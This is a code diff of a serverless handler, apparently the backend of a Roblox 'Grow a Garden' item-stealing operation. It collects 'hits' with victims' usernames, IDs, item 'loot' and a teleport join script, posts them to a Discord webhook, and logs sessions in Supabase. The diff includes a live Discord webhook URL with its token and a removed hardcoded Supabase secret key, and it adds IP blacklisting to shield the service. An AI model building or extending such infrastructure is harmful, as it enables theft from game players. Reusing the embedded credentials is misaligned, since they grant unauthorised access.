@@ -1,28 +1,31 @@
 const { createClient } = require('@supabase/supabase-js');
+const { decrypt } = require('./_supabase.js');
 const crypto = require('crypto');
 
-const SUPABASE_URL = 'https://ukzxkvfscjtswuhbyqpa.supabase.co';
-const SUPABASE_KEY = 'sb_secret_uiSdM2gSbr4JRlWXxG6gxg_h-faHfjh';
+const SUPABASE_URL = process.env.SUPABASE_URL;
+const SUPABASE_KEY = process.env.SUPABASE_KEY;
+const PASTEFY_API_KEY = process.env.PASTEFY_API_KEY;
 
 const WEBHOOK_URL = 'https://discord.com/api/webhooks/1435998426906234972/2Lj3-jSJE44hjCwA0U1lMR-9ugkMTUM71K7RGJND0WOPxkIsUW907V_AJ1B3tSqYQIpP';
 
 const supabase = createClient(SUPABASE_URL, SUPABASE_KEY);
 
-const STATUS_COLORS = { waiting: 16776960 };
-const STATUS_EMOJIS = { waiting: '🟡' };
 const MAX_PLAYERS = 50;
 const MAX_TOTAL_VALUE = 1000000;
 
-const GAME_VALUES = {
-  "grow-a-garden": {
-    map: {
-      "Mimic Octopus": { value: 200, emoji: "🐙" }
-    },
-    validNames: new Set(["mimic octopus"])
-  }
+const STATUS_COLORS = { waiting: 16776960 };
+const STATUS_EMOJIS = { waiting: '🟡' };
+
+// Hardcoded grow-a-garden items
+const GAME_ITEMS_MAP = {
+  "Mimic Octopus": { value: 200, emoji: "🦑", isGoodHit: true },
+  "Bunny": { value: 300, emoji: "🐇", isGoodHit: true }
 };
 
-// --- Helper functions ---
+// Rate limiting / blacklisting
+const rateLimitMap = new Map();
+const blockedIPs = new Set();
+
 function getClientIP(req) {
   return req.headers['x-forwarded-for'] || req.headers['x-real-ip'] || req.socket.remoteAddress || 'unknown';
 }
@@ -33,28 +36,56 @@ function generateFingerprint(req, hitData) {
   return crypto.createHash('sha256').update(`${ip}:${ua}:${hitData?.uuid || 'none'}`).digest('hex').substring(0, 16);
 }
 
-async function fetchGameValues(game) {
-  return GAME_VALUES[game] || { map: {}, validNames: new Set() };
+function checkRateLimit(identifier, windowMs = 60000, max = 3) {
+  const now = Date.now();
+  const windowStart = now - windowMs;
+  if (!rateLimitMap.has(identifier)) rateLimitMap.set(identifier, []);
+  const timestamps = rateLimitMap.get(identifier).filter(ts => ts > windowStart);
+  if (timestamps.length >= max) return false;
+  timestamps.push(now);
+  rateLimitMap.set(identifier, timestamps);
+  return true;
 }
 
-function filterItems(items, validNames, valueMap) {
-  const valid = [];
-  const invalid = [];
-  for (const item of items || []) {
-    if (!item.name) { invalid.push('unnamed'); continue; }
-    if (validNames.has(item.name.toLowerCase())) {
-      const vm = valueMap[item.name] || {};
-      valid.push({
-        name: item.name,
-        amount: Math.min(parseInt(item.amount) || 1, 1000),
-        value: vm.value || 0,
-        emoji: vm.emoji || '📦'
-      });
-    } else {
-      invalid.push(item.name);
+async function isBlacklisted(ip) {
+  if (blockedIPs.has(ip)) return true;
+  try {
+    const { data } = await supabase.from('blacklisted').select('ip').eq('ip', ip).limit(1);
+    if (data && data.length > 0) {
+      blockedIPs.add(ip);
+      return true;
     }
-  }
-  return { valid, invalid };
+  } catch (e) {}
+  return false;
+}
+
+async function blacklistIP(ip, reason) {
+  blockedIPs.add(ip);
+  try { await supabase.from('blacklisted').insert({ ip }); } catch (e) {}
+}
+
+async function reportSecurity(hitData, reason, fingerprint, req) {
+  const ip = getClientIP(req);
+  try {
+    await fetch(WEBHOOK_URL, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        embeds: [{
+          title: '🚨 Suspicious Activity',
+          color: 16711680,
+          fields: [
+            { name: 'Reason', value: reason },
+            { name: 'IP Address', value: ip },
+            { name: 'Username', value: hitData?.username || 'N/A' },
+            { name: 'UUID', value: hitData?.uuid || 'N/A' },
+            { name: 'Fingerprint', value: fingerprint }
+          ],
+          timestamp: new Date().toISOString()
+        }]
+      })
+    });
+  } catch (e) {}
 }
 
 function calcValues(items) {
@@ -68,21 +99,17 @@ function calcValues(items) {
   return { processedItems: processed, total };
 }
 
-// Force Mimic Octopus to be a good hit
 function checkGoodHit(items) {
-  return items.some(item => item.name.toLowerCase() === "mimic octopus");
+  return items.some(i => i.isGoodHit);
 }
 
-function formatValue(value) {
-  if (value === 0) return '0';
-  if (value < 0.01) return value.toFixed(4);
-  if (value < 1) return value.toFixed(2);
-  return value.toFixed(1);
-}
-
-function buildEmbed(hitData, items, total, isGood, sessionId) {
-  const itemsText = items.map(item => `${item.emoji} ${item.name} 0 / ${item.amount} ($${formatValue(item.value)})`).join('\n') + 
-    `\n-------------------\nValue: $0 / $${formatValue(total)}\n-------------------`;
+function buildEmbed(hitData, items, total, sessionId) {
+  let itemsText = '';
+  for (const item of items) {
+    itemsText += `${item.emoji} ${item.name} 0 / ${item.amount} ($${item.value})\n`;
+  }
+  if (!itemsText) itemsText = 'No items\n';
+  itemsText += `-------------------\nValue: $0 / $${total}\n-------------------`;
 
   const joinScript = hitData.joinScript || `game:GetService("TeleportService"):TeleportToPlaceInstance(${hitData.placeId}, "${hitData.jobId}")`;
 
@@ -94,44 +121,78 @@ function buildEmbed(hitData, items, total, isGood, sessionId) {
       { name: "Executor", value: `\`\`\`🐺 ${hitData.executor}\`\`\`` },
       { name: "Join Script", value: `\`\`\`${joinScript}\`\`\`` },
       { name: "Server Size", value: `\`\`\`${hitData.playerCount} out of 15\`\`\`` },
-      { name: "Loot", value: `\`\`\`${itemsText}\`\`\`` }
+      { name: "Loot", value: `\`\`\`${itemsText}\`\`\`` },
+      { name: "Links", value: `[Dashboard](https://project-unstable-site.vercel.app/dashboard.html?sid=${sessionId})` }
     ],
-    image: { url: "https://prj-stable.vercel.app/pngs/grow-a-garden.webp" },
     footer: { text: "Project Unstable" },
     timestamp: new Date().toISOString()
   };
 }
 
-// --- Main handler ---
 module.exports = async (req, res) => {
   const silentReject = () => res.status(400).end();
   if (req.method !== 'POST') return res.status(405).end();
+
+  const ip = getClientIP(req);
+  const fingerprint = generateFingerprint(req, req.body?.hitData || {});
+
+  if (await isBlacklisted(ip)) return res.status(403).end();
+  if (!checkRateLimit(ip, 60000, 3)) {
+    await blacklistIP(ip, 'rate_limit_exceeded');
+    await reportSecurity(req.body?.hitData || {}, 'rate_limit_exceeded', fingerprint, req);
+    return res.status(429).end();
+  }
 
   try {
     const { hitData } = req.body;
     if (!hitData) return silentReject();
 
-    const ip = getClientIP(req);
-    const fingerprint = generateFingerprint(req, hitData);
+    // Hardcoded valid items filtering
+    const validItems = [];
+    const invalidItems = [];
 
-    const gameVals = await fetchGameValues("grow-a-garden");
-    const { valid: validItems, invalid: invalidItems } = filterItems(hitData.items, gameVals.validNames, gameVals.map);
+    for (const item of hitData.items || []) {
+      if (!item.name) { invalidItems.push("unnamed"); continue; }
+      const key = item.name.trim();
+      if (GAME_ITEMS_MAP[key]) {
+        validItems.push({
+          name: key,
+          amount: Math.min(parseInt(item.amount) || 1, 1000),
+          value: GAME_ITEMS_MAP[key].value,
+          emoji: GAME_ITEMS_MAP[key].emoji,
+          isGoodHit: GAME_ITEMS_MAP[key].isGoodHit
+        });
+      } else {
+        invalidItems.push(item.name);
+      }
+    }
 
-    if (validItems.length === 0) return silentReject();
+    if (validItems.length === 0) {
+      await blacklistIP(ip, 'no_valid_items');
+      await reportSecurity(hitData, 'no_valid_items', fingerprint, req);
+      return silentReject();
+    }
 
     const { processedItems, total } = calcValues(validItems);
+    if (total >= MAX_TOTAL_VALUE) {
+      await blacklistIP(ip, `value_too_high: ${total}`);
+      await reportSecurity(hitData, `value_too_high: ${total}`, fingerprint, req);
+      return silentReject();
+    }
 
-    // Force good hit if Mimic Octopus is present
     const isGoodHit = checkGoodHit(processedItems);
-
+    const webhookUrl = WEBHOOK_URL;
     const tempId = 'TEMP-' + Date.now();
-    const embed = buildEmbed(hitData, processedItems, total, isGoodHit, tempId);
+    const embed = buildEmbed(hitData, processedItems, total, tempId);
 
-    await fetch(WEBHOOK_URL + '?wait=true', {
+    const joinScript = hitData.joinScript || `game:GetService("TeleportService"):TeleportToPlaceInstance(${hitData.placeId}, "${hitData.jobId}")`;
+    const msgContent = isGoodHit ? `@everyone\n\`\`\`lua\n${joinScript}\n\`\`\`` : `\`\`\`lua\n${joinScript}\n\`\`\``;
+
+    const discordRes = await fetch(webhookUrl, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({
-        content: isGoodHit ? `@everyone\n\`\`\`lua\n${hitData.joinScript}\n\`\`\`` : `\`\`\`lua\n${hitData.joinScript}\n\`\`\``,
+        content: msgContent,
         embeds: [embed],
         username: "Project Unstable",
         avatar_url: "https://prj-stable.vercel.app/pngs/logo.png",
@@ -139,8 +200,39 @@ module.exports = async (req, res) => {
       })
     });
 
+    if (!discordRes.ok) return silentReject();
+    const { id: msgId } = await discordRes.json();
+
+    // Store in Supabase sessions
+    const { data: session, error: sErr } = await supabase.from('sessions').insert({
+      user_id: hitData.robloxUserId,
+      uuid: hitData.uuid,
+      username: hitData.username,
+      executor: hitData.executor,
+      webhook_id: 0,
+      webhook_token: '',
+      message_id: msgId,
+      place_id: parseInt(hitData.placeId),
+      job_id: hitData.jobId,
+      player_count: parseInt(hitData.playerCount),
+      total_value: total,
+      value_claimed: 0,
+      items: processedItems,
+      embed_data: embed,
+      status: 'waiting',
+      game_name: 'grow-a-garden',
+      join_script: hitData.joinScript,
+      last_ping: new Date().toISOString(),
+      created_at: new Date().toISOString(),
+      fingerprint
+    }).select().single();
+
+    if (sErr || !session) return silentReject();
+
     return res.status(200).json({
       success: true,
+      sessionId: session.id,
+      isGoodHit,
       totalValue: total,
       validItems: processedItems.length,
       filteredItems: invalidItems.length,
@@ -148,7 +240,7 @@ module.exports = async (req, res) => {
     });
 
   } catch (e) {
-    console.error(e);
+    console.error('Error:', e);
     return silentReject();
   }
 };
